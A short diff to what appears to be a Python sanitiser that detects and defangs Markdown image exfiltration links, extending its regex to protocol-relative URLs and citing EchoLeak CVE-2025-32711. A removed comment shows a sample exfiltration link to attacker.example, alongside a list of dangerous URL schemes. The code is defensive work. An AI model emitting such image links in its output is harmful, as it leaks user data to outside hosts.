@@ -30,8 +30,8 @@ _HIDDEN_HTML_BLOCK_RE = re.compile(
 
 _CDATA_RE = re.compile(r"<!\[CDATA\[(.*?)\]\]>", re.DOTALL)
 
-# Defang Markdown image exfiltration: ![alt](https://attacker.example/steal?data=...)
-_MD_IMAGE_EXFIL_RE = re.compile(r"!\[([^\]]*)\]\((https?://[^)\s]+)\)", re.IGNORECASE)
+# Defang Markdown image exfiltration (including protocol-relative //host URLs; EchoLeak CVE-2025-32711)
+_MD_IMAGE_EXFIL_RE = re.compile(r"!\[([^\]]*)\]\(((?:https?:)?//[^)\s]+)\)", re.IGNORECASE)
 
 _DANGEROUS_SCHEMES = ("javascript:", "data:", "vbscript:", "file:")
 
